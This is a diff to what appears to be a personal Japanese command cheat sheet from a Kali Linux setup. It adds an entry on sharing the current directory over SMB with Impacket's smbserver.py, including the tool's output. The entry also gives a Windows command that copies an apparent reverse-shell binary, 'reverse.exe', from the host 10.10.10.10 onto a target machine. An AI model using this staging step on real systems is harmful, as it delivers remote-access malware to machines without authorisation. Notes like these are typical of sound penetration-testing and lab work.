@@ -158,5 +158,38 @@ sudo du -xh / --max-depth=1 | sort -h
 ```
 
 ## Tag
+# カレントディレクトリをSMB共有として公開
 
-du,デスク,使用量
+## Message
+
+- `kali` : windowsから見える共有名。1
+- `.` : 共有するパス。この場合はカレントディレクトリ。
+
+windowsからは以下のコマンドで、ファイルの取得が可能。
+
+```ps1
+copy \\10.10.10.10\kali\reverse.exe C:\Temp/reverse.exe
+```
+
+## Command
+
+```bash pty
+sudo -S python3 /usr/share/doc/python3-impacket/examples/smbserver.py kali .
+```
+
+## Result
+
+```bash stdout
+[sudo] password for banister: 
+Impacket v0.13.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0
+[*] Callback added for UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0
+^C
+Interrupted, exiting...
+
+```
+
+## Tag
+
+samba,SMB,共有
